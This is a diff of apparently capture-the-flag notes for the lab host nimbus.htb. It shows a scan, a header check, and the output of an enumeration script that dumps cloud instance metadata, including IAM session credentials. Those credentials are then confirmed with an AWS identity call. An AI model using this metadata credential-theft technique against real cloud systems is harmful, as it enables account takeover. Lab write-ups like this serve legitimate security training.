@@ -18,3 +18,45 @@ PORT   STATE SERVICE REASON
 |_http-title: Did not follow redirect to http://nimbus.htb
 
 Nmap done: 1 IP address (1 host up) scanned in 634.79 seco
+
+Looking at the header information
+
+curl -I nimbus.htb
+HTTP/1.1 200 OK
+Server: nginx/1.24.0 (Ubuntu)
+Date: Wed, 02 Dec 2026 16:18:37 GMT
+Content-Type: text/html; charset=utf-8
+Content-Length: 1922
+Connection: keep-alive
+
+python3 enumerator_script.py 
+/latest/meta-data/ami-id: ami-0c55b159cbfafe1f0
+/latest/meta-data/hostname: ip-10-0-1-42.ec2.internal
+/latest/meta-data/instance-id: i-0a1b2c3d4e5f6789a
+/latest/meta-data/instance-type: t3.medium
+/latest/meta-data/local-hostname: ip-10-0-1-42.ec2.internal
+/latest/meta-data/local-ipv4: 10.0.1.42
+/latest/meta-data/iam/info: {
+  "Code": "Success",
+  "LastUpdated": "2025-01-15T12:34:56Z",
+  "InstanceProfileArn": "arn:aws:iam::847219365028:instance-profile/nimbus-web-profile",
+  "InstanceProfileId": "AIPAQX4PG7L2K9M3N5R8K"
+}
+/latest/meta-data/placement/availability-zone: us-east-1a
+/latest/meta-data/placement/region: us-east-1
+/latest/meta-data/iam/security-credentials/nimbus-web-role: {
+  "Code": "Success",
+  "LastUpdated": "2026-12-03T18:24:46Z",
+  "Type": "AWS-HMAC",
+  "AccessKeyId": "ASIAQX4PG7L2K9M3N5R8",
+  "SecretAccessKey": "bXJ7K8mP/q2Hf+vN9wT4LcRe5Y1Aoz3DhU6gKjQs",
+  "Token": "IQoJb3JpZ2luX2VjEHQaCXVzLWVhc3QtMSJGMEQCIBhV9zPmK3wQjL4nT8vR2xY7AoFqUk5HsP6BeMcW1aDgAiAR4tNoXzKp8VnJqL7mC3xY9FhWdQ5GBPmRkX2vT8jY6yqsAQiK//////////8BEAEaDDAwMDAwMDAwMDAwMCIMNZ5tQ7vEX2pKlHfqKtoBQwK5HmBcN4gXjVrUe1Pk9YsZ7DqWfThN3bMRoLYyJsKn8GpVxAcQ5VeWk2HiqXbF6CnXmM4PdYpL3rJzKqGtNvBfHcWyXa8jPzTn5LRMkV1QbWdAyKpGfHzNvU8TmEcL2qPdRhJsKgGn3VyXmFbBcNJ7QrHe5VpDxKfM",
+  "Expiration": "2026-12-04T00:24:46Z"
+}
+
+$ aws --profile nimbus sts get-caller-identity
+{
+    "UserId": "AROAQX4PG7L2K9M3N5R8H:i-0a1b2c3d4e5f6789a",
+    "Account": "847219365028",
+    "Arn": "arn:aws:sts::847219365028:assumed-role/nimbus-web-role/i-0a1b2c3d4e5f6789a"
+}
